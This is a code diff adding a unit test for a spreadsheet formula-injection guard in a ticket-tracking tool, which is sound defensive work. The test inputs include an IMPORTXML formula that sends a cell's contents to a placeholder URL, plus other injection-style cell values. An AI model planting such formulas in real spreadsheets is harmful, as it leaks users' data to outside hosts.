@@ -13,6 +13,7 @@ import {
   findDuplicate,
   findOpenSimilarTickets,
   firstEmptyRow,
+  guardFormulaCell,
   isRowEmpty,
   parseRowArg,
   parseMsArg,
@@ -199,6 +200,17 @@ test('validate rejects Dispatched/Resolved for new tickets', () => {
     const { errors } = validateTicket({ ...TICKET, status: s }, DD);
     assert.ok(errors.some((e) => e.includes('lifecycle')), s);
   }
+});
+
+test('guardFormulaCell prefixes formula-leading cells, leaves plain text alone', () => {
+  assert.equal(guardFormulaCell('=IMPORTXML("https://x/?a="&A2,"//a")'), "'=IMPORTXML(\"https://x/?a=\"&A2,\"//a\")");
+  assert.equal(guardFormulaCell('+SUM(A1)'), "'+SUM(A1)");
+  assert.equal(guardFormulaCell('-5'), "'-5");
+  assert.equal(guardFormulaCell('@cmd'), "'@cmd");
+  assert.equal(guardFormulaCell('\t=cmd'), "'\t=cmd");
+  assert.equal(guardFormulaCell('No Power'), 'No Power');
+  assert.equal(guardFormulaCell(''), '');
+  assert.equal(guardFormulaCell(0), 0);
 });
 
 test('buildRow maps the 21 A:U cells, Ticket # blank, R TRUE, T FALSE, U 1', () => {
